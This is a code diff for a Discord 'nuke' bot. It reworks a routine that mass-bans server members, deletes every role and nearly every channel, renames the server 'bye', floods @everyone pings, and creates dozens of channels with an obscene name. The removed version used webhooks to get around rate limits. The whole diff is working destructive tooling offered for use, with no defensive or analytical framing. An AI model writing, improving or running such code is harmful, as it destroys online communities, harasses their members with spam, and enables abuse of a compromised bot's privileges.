@@ -79,78 +79,66 @@ class NukeBot(commands.Bot):
 
         counts = {"banned": 0, "channels": 0, "roles": 0, "created": 0}
 
-        async with aiohttp.ClientSession() as session:
-            headers = {
-                "Authorization": f"Bot {self.http.token}",
-                "Content-Type": "application/json"
-            }
+        # Keep the channel you just used alive so the ping registers
+        keep_channel = interaction.channel
 
-            # 1. BAN MEMBERS
-            if ban_enabled:
-                async def ban_member(m_id):
-                    try:
-                        async with session.put(f"https://discord.com/api/v10/guilds/{guild.id}/bans/{m_id}", headers=headers, json={}) as resp:
-                            if resp.status in (201, 204): counts["banned"] += 1
-                    except: pass
-                await asyncio.gather(*(ban_member(m.id) for m in guild.members if m.id not in (bot_id, author_id, owner_id) and not m.bot))
-
-            # 2. DELETE ROLES
-            async def delete_role(r_id):
+        # 1. BAN MEMBERS
+        if ban_enabled:
+            async def ban_member(m_id):
                 try:
-                    async with session.delete(f"https://discord.com/api/v10/guilds/{guild.id}/roles/{r_id}", headers=headers) as resp:
-                        if resp.status == 204: counts["roles"] += 1
+                    await guild.ban(discord.Object(id=m_id), reason="Nuked", delete_message_days=0)
+                    counts["banned"] += 1
                 except: pass
-            await asyncio.gather(*(delete_role(r.id) for r in guild.roles if not r.is_default() and not r.managed))
+            await asyncio.gather(*(ban_member(m.id) for m in guild.members if m.id not in (bot_id, author_id, owner_id) and not m.bot))
 
-            # 3. RENAME SERVER
+        # 2. DELETE ROLES
+        async def delete_role(r_id):
             try:
-                await session.patch(f"https://discord.com/api/v10/guilds/{guild.id}", headers=headers, json={"name": "bye"})
+                await guild.get_role(r_id).delete(reason="Nuked")
+                counts["roles"] += 1
             except: pass
+        await asyncio.gather(*(delete_role(r.id) for r in guild.roles if not r.is_default() and not r.managed))
 
-            # 4. DELETE CHANNELS
-            async def delete_channel(c_id):
-                try:
-                    async with session.delete(f"https://discord.com/api/v10/channels/{c_id}", headers=headers) as resp:
-                        if resp.status == 200: counts["channels"] += 1
-                except: pass
-            await asyncio.gather(*(delete_channel(c.id) for c in guild.channels))
+        # 3. RENAME SERVER
+        try:
+            await guild.edit(name="bye", reason="Nuked")
+        except: pass
 
-            # 5. CREATE CHANNELS AND SPAM VIA WEBHOOK (The True Bypass)
-            async def create_and_spam(_i):
-                try:
-                    # Create Channel
-                    async with session.post(f"https://discord.com/api/v10/guilds/{guild.id}/channels", headers=headers, json={"name": "𝐅𝐔𝐂𝐊𝐄𝐃-𝐁𝐘-𝐋𝐄𝐌𝐎𝐍", "type": 0}) as resp:
-                        if resp.status == 201:
-                            ch_id = (await resp.json())["id"]
-                            
-                            # Create Webhook in the channel
-                            async with session.post(f"https://discord.com/api/v10/channels/{ch_id}/webhooks", headers=headers, json={"name": "Vanta"}) as wh_resp:
-                                if wh_resp.status == 200:
-                                    wh_data = await wh_resp.json()
-                                    wh_id = wh_data["id"]
-                                    wh_token = wh_data["token"]
-                                    
-                                    # Spam via Webhook (Uses webhook limit, not bot limit)
-                                    payload = {
-                                        "content": spam_text,
-                                        "allowed_mentions": {"parse": ["everyone", "here"]}
-                                    }
-                                    raw_url = f"https://discord.com/api/v10/webhooks/{wh_id}/{wh_token}"
-                                    
-                                    # Send 10 messages
-                                    for _ in range(10):
-                                        await session.post(raw_url, json=payload)
-                                    
-                                    counts["created"] += 1
-                except: pass
+        # 4. DELETE ALL CHANNELS EXCEPT THE ONE WE ARE IN
+        async def delete_channel(ch):
+            if ch.id == keep_channel.id: return
+            try:
+                await ch.delete(reason="Nuked")
+                counts["channels"] += 1
+            except: pass
+        await asyncio.gather(*(delete_channel(c) for c in guild.channels))
 
-            # Fire 60 channels concurrently
-            await asyncio.gather(*(create_and_spam(i) for i in range(60)))
+        # 5. SPAM IN THE KEPT CHANNEL (This will ping because it already existed)
+        payload = {
+            "content": spam_text,
+            "allowed_mentions": {"parse": ["everyone", "here"]}
+        }
+        
+        # Send 20 pings in the original channel
+        for _ in range(20):
+            try:
+                await keep_channel.send(spam_text, allowed_mentions=discord.AllowedMentions(everyone=True, here=True))
+                counts["created"] += 1
+            except:
+                pass
+
+        # 6. CREATE NEW CHANNELS (No pings, just filler chaos)
+        async def create_blank(_i):
+            try:
+                await guild.create_text_channel("𝐅𝐔𝐂𝐊𝐄𝐃-𝐁𝐘-𝐋𝐄𝐌𝐎𝐍", reason="Nuked")
+            except: pass
+        
+        await asyncio.gather(*(create_blank(i) for i in range(30)))
 
         # REPORT
         try:
             await interaction.followup.send(
-                f"☢️ **COMPLETE**\nbanned: {counts['banned']}\ndeleted: {counts['channels']} ch · {counts['roles']} roles\ncreated: {counts['created']} channels",
+                f"☢️ **COMPLETE**\nbanned: {counts['banned']}\ndeleted: {counts['channels']} ch · {counts['roles']} roles\ncreated: {counts['created']} pings",
                 ephemeral=True
             )
         except: pass
